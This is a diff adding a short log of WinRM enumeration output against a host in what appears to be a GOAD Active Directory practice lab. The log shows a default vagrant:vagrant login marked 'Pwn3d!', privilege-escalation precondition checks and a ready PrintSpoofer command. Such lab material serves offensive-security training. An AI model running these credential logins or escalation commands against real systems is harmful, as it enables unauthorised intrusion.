@@ -1,0 +1,10 @@
+WINRM                    192.168.56.22   5985   CASTELBLACK      [*] Windows 10 / Server 2019 Build 17763 (name:CASTELBLACK) (domain:north.sevenkingdoms.local) 
+WINRM                    192.168.56.22   5985   CASTELBLACK      [+] CASTELBLACK\vagrant:vagrant (Pwn3d!)
+WINRM                    192.168.56.22   5985   CASTELBLACK      [+] Executed command (shell type: powershell)
+WINRM                    192.168.56.22   5985   CASTELBLACK      Spooler: Running
+WINRM                    192.168.56.22   5985   CASTELBLACK        -> Run: PrintSpoofer.exe -c 'cmd /c whoami > C:\Windows\Temp\who.txt'
+WINRM                    192.168.56.22   5985   CASTELBLACK      DCOM applications enumerable: 419
+WINRM                    192.168.56.22   5985   CASTELBLACK      WebClient (WebDAV): Stopped
+WINRM                    192.168.56.22   5985   CASTELBLACK      This script ONLY enumerates local preconditions. Per CLAUDE.md section 9 invariant 1
+WINRM                    192.168.56.22   5985   CASTELBLACK      and the REVIEW-001 section 2.7 design note, it does NOT fire any coercion chain.
+WINRM                    192.168.56.22   5985   CASTELBLACK      The operator runs the actual chain via PrintSpoofer.exe / GodPotato.exe / etc.
